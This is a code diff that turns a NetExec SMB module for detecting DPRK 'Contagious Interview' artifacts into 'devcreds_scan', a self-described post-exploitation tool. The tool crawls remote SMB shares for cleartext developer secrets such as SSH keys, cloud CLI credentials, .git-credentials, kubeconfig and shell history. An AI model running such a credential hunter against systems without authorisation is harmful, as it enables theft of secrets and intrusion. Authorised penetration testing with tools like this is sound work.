@@ -1,18 +1,23 @@
 """
-NetExec SMB module: contagious_scan
+NetExec SMB module: devcreds_scan
 
-Detects "Contagious Interview" (DPRK / Lazarus Group) fake-job-interview repository
-payload artifacts on reachable SMB shares. The heavy lifting lives in the sibling
-``detector.py`` file (pure Python, no nxc/impacket imports) so the detection rules can
-be tested offline against the ``fixtures/`` directory.
+Post-exploitation credential hunter for developer workstations. Scans reachable SMB
+shares for cleartext tokens and credentials saved by developer tooling: GitHub CLI
+hosts.yml, .git-credentials, .npmrc, .netrc, .env files, cloud CLI credentials
+(AWS/Azure/gcloud), kubeconfig, Docker config, .pypirc, SSH private keys,
+.vault-token, shell history and credential-bearing git config URLs.
 
-Install: copy BOTH ``contagious_scan.py`` and ``detector.py`` into the NetExec user
+The heavy lifting lives in the sibling ``detector.py`` file (pure Python, no
+nxc/impacket imports) so the detection rules can be tested offline against the
+``fixtures/`` directory.
+
+Install: copy BOTH ``devcreds_scan.py`` and ``detector.py`` into the NetExec user
 modules directory (``~/.nxc/modules/`` or ``$NXC_PATH/modules/``).
 
 Usage:
-    nxc smb <target> -u <user> -p <pass> -M contagious_scan
-    nxc smb <target> -u <user> -p <pass> -M contagious_scan -o CONTAGIOUS_SCAN_PATH='C$\\Users'
-    nxc smb <target> -u <user> -p <pass> -M contagious_scan -o SCAN_ALL_SHARES=True
+    nxc smb <target> -u <user> -p <pass> -M devcreds_scan
+    nxc smb <target> -u <user> -p <pass> -M devcreds_scan -o DEVCREDS_SCAN_PATH='C$\\Users'
+    nxc smb <target> -u <user> -p <pass> -M devcreds_scan -o SCAN_ALL_SHARES=True
 """
 
 import importlib.util
@@ -30,7 +35,7 @@ def _load_detector():
     path = os.path.join(here, "detector.py")
     if not os.path.isfile(path):
         raise FileNotFoundError(path)
-    spec = importlib.util.spec_from_file_location("contagious_detector", path)
+    spec = importlib.util.spec_from_file_location("devcreds_detector", path)
     module = importlib.util.module_from_spec(spec)
     spec.loader.exec_module(module)
     return module
@@ -47,8 +52,12 @@ class _SizeLimitExceeded(Exception):
 
 
 class NXCModule:
-    name = "contagious_scan"
-    description = "Detects Contagious Interview (DPRK/Lazarus) fake-job repo artifacts (VS Code tasks, whitespace/bidi hiding, package.json lifecycle scripts, git hooks, SVGs, JS obfuscation)"
+    name = "devcreds_scan"
+    description = (
+        "Hunts cleartext developer tokens/credentials on SMB shares "
+        "(gh hosts.yml, .git-credentials, .npmrc, .netrc, .env, AWS/Azure/gcloud, "
+        "kubeconfig, Docker, .pypirc, SSH keys, .vault-token, shell history, .gitconfig)"
+    )
     supported_protocols = ["smb"]
     category = CATEGORY.ENUMERATION
 
@@ -57,6 +66,7 @@ class NXCModule:
         self.roots = []
         self.explicit_roots = False
         self.scan_all_shares = False
+        self.scan_token_prefixes = False
         self.max_depth = 6
         self.max_file_size = 2 * 1024 * 1024
         self.max_files = 2000
@@ -70,9 +80,10 @@ class NXCModule:
 
     def options(self, context, module_options):
         """
-        CONTAGIOUS_SCAN_PATH   Comma-separated roots to scan as SHARE or SHARE\\subdir (Default: C$\\Users)
-        SCAN_PATH              Alias for CONTAGIOUS_SCAN_PATH
+        DEVCREDS_SCAN_PATH   Comma-separated roots to scan as SHARE or SHARE\\subdir (Default: C$\\Users)
+        SCAN_PATH              Alias for DEVCREDS_SCAN_PATH
         SCAN_ALL_SHARES        Also enumerate and scan every readable disk share root (Default: False)
+        SCAN_TOKEN_PREFIXES    Also sweep arbitrary text files <=1 MB for common token prefixes (Default: False)
         MAX_DEPTH              Max directory recursion depth below each root (Default: 6)
         MAX_FILE_SIZE          Max file size in bytes to download and inspect (Default: 2097152 / 2 MB)
         MAX_FILES              Max candidate files to inspect per host (Default: 2000)
@@ -80,10 +91,10 @@ class NXCModule:
         try:
             self.detector = _load_detector()
         except Exception as exc:
-            context.log.fail(f"contagious_scan: cannot load detector.py next to the module: {exc}")
+            context.log.fail(f"devcreds_scan: cannot load detector.py next to the module: {exc}")
             return False
 
-        raw_path = module_options.get("CONTAGIOUS_SCAN_PATH", module_options.get("SCAN_PATH", "")).strip()
+        raw_path = module_options.get("DEVCREDS_SCAN_PATH", module_options.get("SCAN_PATH", "")).strip()
         self.roots = []
         for part in raw_path.split(","):
             part = part.strip().replace("/", "\\").strip("\\")
@@ -96,16 +107,17 @@ class NXCModule:
             self.roots.append((share.strip(), sub.strip("\\")))
         self.explicit_roots = bool(self.roots)
         self.scan_all_shares = _parse_bool(module_options.get("SCAN_ALL_SHARES"), False)
+        self.scan_token_prefixes = _parse_bool(module_options.get("SCAN_TOKEN_PREFIXES"), False)
 
         try:
             self.max_depth = int(module_options.get("MAX_DEPTH", 6))
             self.max_file_size = int(module_options.get("MAX_FILE_SIZE", 2 * 1024 * 1024))
             self.max_files = int(module_options.get("MAX_FILES", 2000))
         except (TypeError, ValueError) as exc:
-            context.log.fail(f"contagious_scan: invalid numeric option: {exc}")
+            context.log.fail(f"devcreds_scan: invalid numeric option: {exc}")
             return False
         if self.max_depth < 0 or self.max_file_size <= 0 or self.max_files <= 0:
-            context.log.fail("contagious_scan: MAX_DEPTH must be >= 0, MAX_FILE_SIZE and MAX_FILES must be > 0")
+            context.log.fail("devcreds_scan: MAX_DEPTH must be >= 0, MAX_FILE_SIZE and MAX_FILES must be > 0")
             return False
 
     # ------------------------------------------------------------------ helpers
@@ -116,10 +128,10 @@ class NXCModule:
             return conn.listPath(share, pattern)
         except (SessionError, NetBIOSTimeout, NetBIOSError) as exc:
             self.errors += 1
-            context.log.debug(f"contagious_scan: listPath failed on {share}\\{folder}: {exc}")
+            context.log.debug(f"devcreds_scan: listPath failed on {share}\\{folder}: {exc}")
         except Exception as exc:
             self.errors += 1
-            context.log.debug(f"contagious_scan: listPath unexpected error on {share}\\{folder}: {exc}")
+            context.log.debug(f"devcreds_scan: listPath unexpected error on {share}\\{folder}: {exc}")
         return None
 
     def _read_remote(self, context, conn, share, remote_path):
@@ -135,13 +147,13 @@ class NXCModule:
             return bytes(buf)
         except _SizeLimitExceeded:
             self.files_skipped_size += 1
-            context.log.debug(f"contagious_scan: file exceeded MAX_FILE_SIZE, skipped: {share}\\{remote_path}")
+            context.log.debug(f"devcreds_scan: file exceeded MAX_FILE_SIZE, skipped: {share}\\{remote_path}")
         except (SessionError, NetBIOSTimeout, NetBIOSError) as exc:
             self.errors += 1
-            context.log.debug(f"contagious_scan: getFile failed on {share}\\{remote_path}: {exc}")
+            context.log.debug(f"devcreds_scan: getFile failed on {share}\\{remote_path}: {exc}")
         except Exception as exc:
             self.errors += 1
-            context.log.debug(f"contagious_scan: getFile unexpected error on {share}\\{remote_path}: {exc}")
+            context.log.debug(f"devcreds_scan: getFile unexpected error on {share}\\{remote_path}: {exc}")
         return None
 
     def _report(self, context, connection, share, remote_path, finding):
@@ -195,7 +207,7 @@ class NXCModule:
                 self._walk(context, connection, share, child_rel, depth + 1)
                 continue
 
-            if not det.should_inspect(child_rel):
+            if not det.should_inspect(child_rel, scan_token_prefixes=self.scan_token_prefixes):
                 continue
             if self.files_scanned >= self.max_files:
                 self.cap_reached = True
@@ -214,10 +226,12 @@ class NXCModule:
                 continue
             try:
                 text = det.decode_bytes(data)
-                findings = det.scan_content(child_rel, text, is_executable=None)
+                findings = det.scan_content(
+                    child_rel, text, scan_token_prefixes=self.scan_token_prefixes
+                )
             except Exception as exc:
                 self.errors += 1
-                context.log.debug(f"contagious_scan: detection error on {share}\\{child_rel}: {exc}")
+                context.log.debug(f"devcreds_scan: detection error on {share}\\{child_rel}: {exc}")
                 continue
             for finding in findings:
                 self._report(context, connection, share, child_rel, finding)
@@ -234,7 +248,7 @@ class NXCModule:
             shares = connection.shares() or []
         except Exception as exc:
             self.errors += 1
-            context.log.debug(f"contagious_scan: share enumeration failed: {exc}")
+            context.log.debug(f"devcreds_scan: share enumeration failed: {exc}")
 
         readable_disks = []
         for share in shares:
@@ -274,7 +288,7 @@ class NXCModule:
             try:
                 self.detector = _load_detector()
             except Exception as exc:
-                context.log.fail(f"contagious_scan: cannot load detector.py: {exc}")
+                context.log.fail(f"devcreds_scan: cannot load detector.py: {exc}")
                 return
 
         self.files_scanned = 0
@@ -287,8 +301,9 @@ class NXCModule:
         roots = self._resolve_roots(context, connection)
         roots_str = ", ".join(f"{s}\\{p}" if p else s for s, p in roots)
         context.log.display(
-            f"Contagious Interview scan on {connection.host}: roots=[{roots_str}] "
-            f"max_depth={self.max_depth} max_file_size={self.max_file_size} max_files={self.max_files}"
+            f"devcreds_scan on {connection.host}: roots=[{roots_str}] "
+            f"max_depth={self.max_depth} max_file_size={self.max_file_size} "
+            f"max_files={self.max_files} scan_token_prefixes={self.scan_token_prefixes}"
         )
 
         for share, sub in roots:
@@ -300,9 +315,9 @@ class NXCModule:
                 self._walk(context, connection, share, "", 0)
 
         if self.cap_reached:
-            context.log.display(f"contagious_scan: reached MAX_FILES={self.max_files}; remaining files skipped on {connection.host}")
+            context.log.display(f"devcreds_scan: reached MAX_FILES={self.max_files}; remaining files skipped on {connection.host}")
         summary = (
-            f"Contagious scan complete on {connection.host}: {self.files_scanned} file(s) inspected, "
+            f"devcreds_scan complete on {connection.host}: {self.files_scanned} file(s) inspected, "
             f"{self.dirs_scanned} dir(s), {self.findings_count} finding(s)"
         )
         if self.files_skipped_size:
@@ -312,4 +327,4 @@ class NXCModule:
         if self.findings_count:
             context.log.highlight(summary)
         else:
-            context.log.display(summary + " - no Contagious Interview artifacts detected")
+            context.log.display(summary + " - no cleartext developer credentials detected")
